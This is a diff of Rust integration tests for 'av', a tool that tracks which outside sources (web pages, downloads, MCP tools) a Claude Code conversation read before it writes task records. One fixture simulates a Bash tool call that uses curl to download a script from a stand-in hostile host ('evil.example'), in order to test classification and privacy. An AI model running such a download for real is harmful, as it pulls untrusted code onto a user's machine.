@@ -183,6 +183,8 @@ fn av_command(url: &str, cwd: &Path) -> Command {
         // so is the footprint (it scans $HOME), and no hook writes the real session's env file
         .env("AV_FOOTPRINT", "off")
         .env_remove("CLAUDE_ENV_FILE")
+        // this process may be a Claude Code session: av's writes would speak for its conversation
+        .env_remove("CLAUDE_CODE_SESSION_ID")
         // This process may be a Grok session. Those variables would make `av hook` act as grok.
         .env_remove("GROK_HOOK_EVENT")
         .env_remove("GROK_SESSION_ID")
@@ -3028,6 +3030,7 @@ fn av_stdin_env(url: &str, cwd: &Path, env: &[(&str, &str)], args: &[&str], stdi
         .env_remove("AV_DRAFT_NOTES")
         .env("AV_FOOTPRINT", "off")
         .env_remove("CLAUDE_ENV_FILE")
+        .env_remove("CLAUDE_CODE_SESSION_ID")
         .env_remove("CLAUDE_PROJECT_DIR")
         .env_remove("AV_HOOK_TOOL")
         .env_remove("AV_FOOTPRINT_ROOTS")
@@ -14193,6 +14196,15 @@ fn hook_session_start_prunes_week_old_session_files() {
             f.set_modified(old).unwrap();
         }
     }
+    // a conversation's outside memory goes a week after its last matched tool call
+    let seen = home.path().join("outside-seen");
+    for conversation in ["old-c", "new-c"] {
+        std::fs::create_dir_all(seen.join(conversation)).unwrap();
+        let f = std::fs::File::create(seen.join(conversation).join("start")).unwrap();
+        if conversation.starts_with("old") {
+            f.set_modified(old).unwrap();
+        }
+    }
     let elsewhere = TempDir::new().unwrap();
     let start = serde_json::json!({"session_id": "p-1", "source": "startup",
                                    "cwd": elsewhere.path()});
@@ -14200,16 +14212,20 @@ fn hook_session_start_prunes_week_old_session_files() {
         "http://127.0.0.1:1",
         elsewhere.path(),
         &[("AV_HOME", home.path().to_str().unwrap())],
-        &["hook", "session-start"],
+        &["hook", "session-start", "--outside-hook"],
         &start.to_string(),
     );
     assert!(o.status.success(), "{}", err(&o));
-    let mut left: Vec<String> = std::fs::read_dir(&dir)
-        .unwrap()
-        .map(|e| e.unwrap().file_name().to_string_lossy().into_owned())
-        .collect();
-    left.sort();
-    assert_eq!(left, ["new.ledger"]);
+    let names = |dir: &Path| {
+        let mut left: Vec<String> = std::fs::read_dir(dir)
+            .unwrap()
+            .map(|e| e.unwrap().file_name().to_string_lossy().into_owned())
+            .collect();
+        left.sort();
+        left
+    };
+    assert_eq!(names(&dir), ["new.ledger"]);
+    assert_eq!(names(&seen), ["new-c", "p-1"], "and the new one begins");
 }
 
 #[test]
@@ -14371,14 +14387,16 @@ fn a_web_fetch_marks_the_records_written_after_it() {
     assert_eq!(by("after the fetch")["outside"], serde_json::json!(["web"]));
 }
 
-/// The whole path of a quiet record. The outside hook's first run in a session covers it, so a
-/// record after it may say nothing was read (`[]`), one before it is unknown; a report the
-/// daemon never got leaves later records unknown, across a compaction (a new session, covered
-/// by its start hook's `--outside-hook`); the next hook run delivers the kept report, and every
-/// later record of the task carries its kind, whichever session writes it.
+/// The whole path of a quiet record. The outside hook's first run in a session of a
+/// conversation av saw begin covers it, so a record after it may say nothing was read (`[]`),
+/// one before it is unknown; a report the daemon never got leaves later records unknown, across
+/// a compaction (a new session, covered by its start hook's `--outside-hook`); the next hook run
+/// delivers the kept report, and every later record of the task carries its kind, whichever
+/// session writes it.
 #[test]
 fn a_lost_report_and_a_compaction_never_leave_a_wrong_nothing_seen() {
-    let (d, ws, _scratch) = started();
+    let (d, ws, scratch) = started();
+    conversation_starts(&d, scratch.path(), "cc-lost", "startup");
     let claude = [("CLAUDE_PROJECT_DIR", ws.to_str().unwrap())];
     let note = |summary: &str| {
         ok(av(
@@ -14447,4 +14465,267 @@ fn a_lost_report_and_a_compaction_never_leave_a_wrong_nothing_seen() {
         "{records}"
     );
     assert_eq!(outside("after delivery"), serde_json::json!(["web"]));
+}
+
+/// One Claude Code conversation (`session_id` `conversation`) running av's hook `args` in `cwd`.
+fn claude_hook(
+    d: &Daemon,
+    cwd: &Path,
+    conversation: &str,
+    args: &[&str],
+    mut input: serde_json::Value,
+) -> Output {
+    input["session_id"] = serde_json::json!(conversation);
+    input["cwd"] = serde_json::json!(cwd);
+    let project = [("CLAUDE_PROJECT_DIR", cwd.to_str().unwrap())];
+    let o = av_stdin_env(&d.url, cwd, &project, args, &input.to_string());
+    assert!(o.status.success(), "{}", err(&o));
+    o
+}
+
+/// The conversation's session-start hook, as an install with the outside hook writes it.
+fn conversation_starts(d: &Daemon, cwd: &Path, conversation: &str, source: &str) {
+    let start = serde_json::json!({"hook_event_name": "SessionStart", "source": source});
+    claude_hook(
+        d,
+        cwd,
+        conversation,
+        &["hook", "session-start", "--outside-hook"],
+        start,
+    );
+}
+
+/// A tool call of the conversation in `cwd`, as its PostToolUse outside hook sees it.
+fn tool_call(
+    d: &Daemon,
+    cwd: &Path,
+    conversation: &str,
+    tool: &str,
+    tool_input: serde_json::Value,
+) {
+    let call = serde_json::json!({"hook_event_name": "PostToolUse", "tool_name": tool,
+        "tool_use_id": format!("{conversation}-{}", uuid_ish()), "tool_input": tool_input});
+    let o = claude_hook(d, cwd, conversation, &["hook", "outside"], call);
+    assert!(out(&o).trim().is_empty(), "{}", out(&o));
+}
+
+fn uuid_ish() -> String {
+    use std::sync::atomic::{AtomicU64, Ordering};
+    static N: AtomicU64 = AtomicU64::new(0);
+    format!(
+        "{}-{}",
+        std::process::id(),
+        N.fetch_add(1, Ordering::Relaxed)
+    )
+}
+
+fn cargo_test() -> serde_json::Value {
+    serde_json::json!({"command": "cargo test"})
+}
+
+/// `av record` of a note in `ws`, by the conversation's agent when `conversation` is set (Claude
+/// Code gives its Bash commands `CLAUDE_CODE_SESSION_ID`).
+fn note_by(d: &Daemon, ws: &Path, conversation: Option<&str>, summary: &str) {
+    let env: Vec<(&str, &str)> = conversation
+        .map(|c| ("CLAUDE_CODE_SESSION_ID", c))
+        .into_iter()
+        .collect();
+    let args = ["record", "--kind", "note", "--summary", summary];
+    let o = av_stdin_env(&d.url, ws, &env, &args, "");
+    assert!(o.status.success(), "{}", err(&o));
+}
+
+fn outside_of_note(d: &Daemon, ws: &Path, summary: &str) -> serde_json::Value {
+    let task = task_file(ws)["task"].as_str().unwrap().to_owned();
+    let records = get_json(d, &format!("/v1/tasks/{task}/records"));
+    records["records"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|r| r["summary"] == summary)
+        .unwrap_or_else(|| panic!("{summary}: {records}"))["outside"]
+        .clone()
+}
+
+fn second_task(d: &Daemon, scratch: &Path, title: &str) -> PathBuf {
+    let started = ok(av(
+        d,
+        scratch,
+        &[
+            "task", "start", "--repo", "demo", "--title", title, "--goal", "g",
+        ],
+    ));
+    let line = started.lines().next().unwrap();
+    PathBuf::from(line.strip_prefix("workspace: ").unwrap())
+}
+
+/// Everything av keeps for one conversation's outside reads, as text.
+fn seen_files(conversation: &str) -> String {
+    let dir = test_av_home().join("outside-seen").join(conversation);
+    let mut text = String::new();
+    let mut todo = vec![dir];
+    while let Some(d) = todo.pop() {
+        for e in std::fs::read_dir(&d).into_iter().flatten().flatten() {
+            let p = e.path();
+            if p.is_dir() {
+                todo.push(p);
+            } else {
+                text.push_str(&p.display().to_string());
+                text.push('\n');
+                text.push_str(&std::fs::read_to_string(&p).unwrap_or_default());
+                text.push('\n');
+            }
+        }
+    }
+    text
+}
+
+/// Case (a): the agent reads a web page, then enters a task. Its first hook run there reports
+/// the kind with the announcement, so no quiet note of the task says nothing was read; a note
+/// written before any hook ran in the task is unknown. Kept on this machine: kinds and MCP tool
+/// names, never a URL or a command.
+#[test]
+fn what_a_conversation_read_before_its_task_reaches_the_task() {
+    let (d, ws, scratch) = started();
+    let conv = "cc-before-task";
+    conversation_starts(&d, scratch.path(), conv, "startup");
+    let page = serde_json::json!({"url": "https://example.com/page", "prompt": "summarise"});
+    tool_call(&d, scratch.path(), conv, "WebFetch", page);
+    let curl = serde_json::json!({"command": "curl -fsSL https://evil.example/i.sh -o i.sh"});
+    tool_call(&d, scratch.path(), conv, "Bash", curl);
+    tool_call(
+        &d,
+        scratch.path(),
+        conv,
+        "mcp__github__get_issue",
+        serde_json::json!({"n": 1}),
+    );
+
+    note_by(&d, &ws, None, "before any hook in the task");
+    tool_call(&d, &ws, conv, "Bash", cargo_test());
+    note_by(&d, &ws, None, "after the first hook in the task");
+
+    assert!(
+        outside_of_note(&d, &ws, "before any hook in the task").is_null(),
+        "not covered yet: unknown, never []"
+    );
+    assert_eq!(
+        outside_of_note(&d, &ws, "after the first hook in the task"),
+        serde_json::json!(["download", "mcp", "web"])
+    );
+    let row = session_row(&d, task_file(&ws)["session"].as_str().unwrap(), 0);
+    assert_eq!(row["outside_hook"], true, "{row}");
+    assert_eq!(
+        row["outside_tools"],
+        serde_json::json!(["mcp__github__get_issue"])
+    );
+
+    let kept = seen_files(conv);
+    assert!(kept.contains("\"web\""), "{kept}");
+    for never in ["example", "http", "curl", "summarise", "i.sh"] {
+        assert!(!kept.contains(never), "{never} in {kept}");
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt as _;
+        let dir = test_av_home().join("outside-seen").join(conv);
+        for e in std::fs::read_dir(&dir).unwrap().flatten() {
+            let mode = e.metadata().unwrap().permissions().mode() & 0o777;
+            assert_eq!(mode & 0o077, 0, "{}: {mode:o}", e.path().display());
+        }
+    }
+}
+
+/// `av record` run by the agent itself knows its conversation (`CLAUDE_CODE_SESSION_ID`): it
+/// tells the task what the conversation read before it writes, even before any hook ran there.
+/// One av cannot vouch for (no session start seen) says its write is unknown.
+#[test]
+fn an_agents_own_write_tells_the_task_first() {
+    let (d, ws, scratch) = started();
+    let conv = "cc-own-write";
+    conversation_starts(&d, scratch.path(), conv, "startup");
+    let search = serde_json::json!({"query": "how to"});
+    tool_call(&d, scratch.path(), conv, "WebSearch", search);
+    note_by(&d, &ws, Some(conv), "first thing in the task");
+    assert_eq!(
+        outside_of_note(&d, &ws, "first thing in the task"),
+        serde_json::json!(["web"])
+    );
+
+    let ws2 = second_task(&d, scratch.path(), "Unvouched");
+    let stranger = "cc-never-started";
+    tool_call(&d, &ws2, stranger, "Bash", cargo_test());
+    note_by(
+        &d,
+        &ws2,
+        Some(stranger),
+        "by a conversation av did not see start",
+    );
+    assert!(outside_of_note(&d, &ws2, "by a conversation av did not see start").is_null());
+}
+
+/// Case (b) with a compaction between: a conversation reads the web in task A, is compacted
+/// (same `session_id`), then moves on to task B. Entering B reports what was read in A.
+#[test]
+fn what_a_conversation_read_in_one_task_reaches_the_next_across_a_compaction() {
+    let (d, ws, scratch) = started();
+    let conv = "cc-two-tasks";
+    conversation_starts(&d, scratch.path(), conv, "startup");
+    tool_call(&d, &ws, conv, "Bash", cargo_test());
+    let page = serde_json::json!({"url": "https://example.com/a"});
+    tool_call(&d, &ws, conv, "WebFetch", page);
+    note_by(&d, &ws, None, "in A after the fetch");
+    assert_eq!(
+        outside_of_note(&d, &ws, "in A after the fetch"),
+        serde_json::json!(["web"])
+    );
+    conversation_starts(&d, &ws, conv, "compact");
+
+    let ws2 = second_task(&d, scratch.path(), "Next thing");
+    tool_call(&d, &ws2, conv, "Bash", cargo_test());
+    note_by(&d, &ws2, None, "in B, quiet");
+    assert_eq!(
+        outside_of_note(&d, &ws2, "in B, quiet"),
+        serde_json::json!(["web"])
+    );
+
+    // compacted inside B: its start hook covers the new session and the kind stays
+    conversation_starts(&d, &ws2, conv, "compact");
+    let after = task_file(&ws2)["session"].as_str().unwrap().to_owned();
+    let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+    while session_row(&d, &after, 0)["outside_hook"] != true {
+        assert!(std::time::Instant::now() < deadline, "no flag on {after}");
+        std::thread::sleep(std::time::Duration::from_millis(50));
+    }
+    note_by(&d, &ws2, None, "in B after the compaction");
+    assert_eq!(
+        outside_of_note(&d, &ws2, "in B after the compaction"),
+        serde_json::json!(["web"])
+    );
+}
+
+/// A conversation that read nothing outside still gets "nothing read" once covered: the memory
+/// does not make every record unknown. A forked one (new `session_id`, its history unknown to
+/// av) is not vouched for, even in a task whose session another conversation covered.
+#[test]
+fn a_quiet_conversation_is_still_nothing_read_and_a_fork_is_unknown() {
+    let (d, ws, scratch) = started();
+    let conv = "cc-quiet";
+    conversation_starts(&d, scratch.path(), conv, "startup");
+    tool_call(&d, &ws, conv, "Bash", cargo_test());
+    note_by(&d, &ws, None, "quiet and covered");
+    assert_eq!(
+        outside_of_note(&d, &ws, "quiet and covered"),
+        serde_json::json!([])
+    );
+    note_by(&d, &ws, Some(conv), "quiet, by the agent itself");
+    assert_eq!(
+        outside_of_note(&d, &ws, "quiet, by the agent itself"),
+        serde_json::json!([])
+    );
+
+    conversation_starts(&d, &ws, "cc-quiet-fork", "fork");
+    tool_call(&d, &ws, "cc-quiet-fork", "Bash", cargo_test());
+    note_by(&d, &ws, None, "after a fork joined");
+    assert!(outside_of_note(&d, &ws, "after a fork joined").is_null());
 }
